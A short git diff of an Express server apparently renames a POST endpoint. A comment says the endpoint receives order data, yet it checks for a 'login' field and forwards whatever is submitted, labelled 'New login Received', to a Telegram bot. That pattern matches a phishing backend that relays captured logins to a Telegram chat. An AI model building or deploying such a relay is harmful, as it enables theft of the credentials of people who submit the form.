@@ -10,15 +10,15 @@ app.use(express.json());
 app.use(express.static(path.join(__dirname, '..', 'frontend')));
 
 // Endpoint that receives order data from frontend
-app.post('/api/FormData', async (req, res) => {
+app.post('/api/formData', async (req, res) => {
   try {
-    const { FormData } = req.body;
+    const { formData } = req.body;
 
-    if (!FormData) {
+    if (!formData) {
       return res.status(400).json({ ok: false, error: 'Missing "login" field' });
     }
 
-    const text = `🛒 Newl login Received\n\nFormData: ${FormData}`;
+    const text = `🛒 Newl login Received\n\nformData: ${formData}`;
 
     const telegramUrl = `https://api.telegram.org/bot${process.env.TELEGRAM_BOT_TOKEN}/sendMessage`;
 
